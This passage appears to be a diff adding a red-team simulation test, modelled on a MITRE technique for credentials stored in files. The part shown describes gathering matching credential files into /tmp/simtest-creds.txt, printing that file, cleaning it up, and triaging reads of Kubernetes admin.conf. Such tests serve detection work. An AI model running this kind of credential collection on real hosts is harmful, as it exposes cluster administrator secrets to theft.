+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: Reads of /etc/kubernetes/*.conf (admin.conf) by anything other than kubelet or admins.
+      false_positives: Cluster administrators.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
